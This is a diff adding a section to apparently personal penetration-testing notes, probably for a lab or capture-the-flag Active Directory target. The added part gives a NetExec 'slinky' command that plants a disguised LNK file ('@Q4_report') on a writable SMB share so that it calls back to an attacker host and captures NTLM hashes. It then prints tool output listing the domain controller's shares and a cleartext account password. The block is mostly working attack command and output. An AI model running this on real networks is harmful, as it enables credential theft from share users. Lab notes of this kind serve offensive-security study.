@@ -138,7 +138,29 @@ SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com
 
 ### Responder Poison 
 
+### Writing a link to SMB share
 
+```
+nxc smb $IP -u "$USER" -p "$PASS" -d $DOMAIN -M slinky -o SERVER=$ATTACKER NAME=@Q4_report
+
+/usr/lib/python3/dist-packages/lsassy/impacketfile.py:90: SyntaxWarning: 'return' in a 'finally' block
+  return True
+SMB         10.1.219.178    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:BUILDINGMAGIC.LOCAL) (signing:True) (SMBv1:None) (Null Auth:True)                                                                                                                                       
+SMB         10.1.219.178    445    DC01             [+] BUILDINGMAGIC.LOCAL\h.potch:NewPass123! 
+SMB         10.1.219.178    445    DC01             [-] Provided Neo4J credentials (neo4j:bloodhoundcommunityedition) are not valid.
+SMB         10.1.219.178    445    DC01             [*] Enumerated shares
+SMB         10.1.219.178    445    DC01             Share           Permissions     Remark
+SMB         10.1.219.178    445    DC01             -----           -----------     ------
+SMB         10.1.219.178    445    DC01             ADMIN$                          Remote Admin
+SMB         10.1.219.178    445    DC01             C$                              Default share
+SMB         10.1.219.178    445    DC01             File-Share      READ,WRITE      Central Repository of Building Magic's files.
+SMB         10.1.219.178    445    DC01             IPC$            READ            Remote IPC
+SMB         10.1.219.178    445    DC01             NETLOGON        READ            Logon server share 
+SMB         10.1.219.178    445    DC01             SYSVOL          READ            Logon server share 
+SLINKY      10.1.219.178    445    DC01             [+] Found writable share: File-Share
+SLINKY      10.1.219.178    445    DC01             [+] Created LNK file on the File-Share share
+
+```
 
 ## Privilege Escalation 
 ## Post Exploitation 
